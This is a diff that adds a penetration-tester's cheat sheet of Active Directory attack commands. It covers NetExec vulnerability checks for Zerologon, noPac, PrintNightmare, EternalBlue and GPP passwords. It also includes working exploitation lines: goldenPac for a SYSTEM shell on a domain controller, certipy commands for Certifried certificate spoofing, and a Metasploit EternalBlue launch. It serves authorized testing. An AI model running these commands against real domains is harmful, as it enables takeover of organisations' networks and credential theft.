@@ -1,0 +1,51 @@
+% ad, privesc, cve
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (Quick Compromise / known-vuln columns).
+; Scan first, exploit only with authorization. nxc has safe check-only modules.
+
+; ---- Checks (non-destructive) ----
+
+# Zerologon (CVE-2020-1472)
+nxc smb <dc_ip> -M zerologon
+
+# noPac (CVE-2021-42278 / 42287)
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M nopac
+
+# PrintNightmare (CVE-2021-1675 / 34527)
+nxc smb <ip> -u '<user>' -p '<password>' -M printnightmare
+
+# MS17-010 EternalBlue
+nxc smb <ip> -M ms17-010
+
+# SMBGhost (CVE-2020-0796)
+nxc smb <ip> -M smbghost
+
+# common CVEs from OS/build via registry
+nxc smb <ip> -u '<user>' -p '<password>' -M enum_cve
+
+# MachineAccountQuota (can you add computers? enables noPac/RBCD)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M maq
+
+# noPac -> straight to a SYSTEM shell on the DC (goldenPac, impacket)
+goldenPac.py -dc-ip <dc_ip> '<domain>/<user>:<password>@<dc_fqdn>'
+
+; ---- Certifried (CVE-2022-26923) ----
+
+# create a machine account, request a cert with a spoofed DNS name
+certipy account create -u '<user>@<domain>' -p '<password>' -user 'attackpc' -pass '<password>' -dns '<dc_fqdn>'
+certipy req -u 'attackpc$@<domain>' -p '<password>' -target <ca_host> -ca '<ca_name>' -template Machine
+
+; ---- Metasploit entry points (CTF / lab) ----
+
+# msf consoles for the classic chains
+msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue"
+
+; ---- GPP MS14-025 (cpassword in SYSVOL) ----
+
+# search SYSVOL for cached GPP passwords
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M gpp_password
+
+; ---- Local privesc enumeration (run on host) ----
+; winPEAS.exe / PrivescCheck.ps1 on Windows; linpeas.sh on Linux.
+; Potato family (PrintSpoofer, GodPotato, RoguePotato) for SeImpersonate service accounts.
